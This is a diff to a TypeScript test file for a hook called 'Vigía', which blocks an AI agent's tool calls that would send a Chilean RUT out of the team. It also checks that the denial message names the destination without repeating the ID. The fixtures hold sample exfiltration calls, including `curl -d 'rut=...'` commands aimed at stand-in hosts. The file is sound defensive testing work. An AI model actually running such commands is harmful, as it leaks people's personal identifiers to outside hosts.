@@ -21,14 +21,17 @@ describe("decide", () => {
   });
 
   it("niega herramientas que sacan el dato fuera", () => {
-    for (const [tool, input] of [
-      ["WebFetch", { url: `https://api.x.com/?rut=${RUT}` }],
-      ["mcp__slack__post_message", { text: `cliente ${RUT}` }],
-      ["Bash", { command: `curl -d 'rut=${RUT}' https://x.com` }],
+    for (const [tool, input, dest] of [
+      ["WebFetch", { url: `https://api.x.com/?rut=${RUT}` }, "api.x.com"],
+      ["mcp__slack__post_message", { text: `cliente ${RUT}` }, "slack"],
+      ["Bash", { command: `curl -d 'rut=${RUT}' https://x.com` }, "x.com"],
+      ["Bash", { command: `curl -d 'rut=${RUT}' x.com` }, "fuera del equipo"],
     ] as const) {
       const d = decide({ hook_event_name: "PreToolUse", tool_name: tool, tool_input: input }, { today });
       expect(d.action, tool).toBe("deny_tool");
       expect(d.message).not.toContain(RUT);
+      // Lo primero que se lee: qué se frenó y a dónde iba.
+      expect(d.message).toMatch(new RegExp(`^🛡 Vigía frenó el envío: 1 RUT iba (a )?${dest.replace(/\./g, "\\.")}\\. No salió nada\\.`));
     }
   });
 
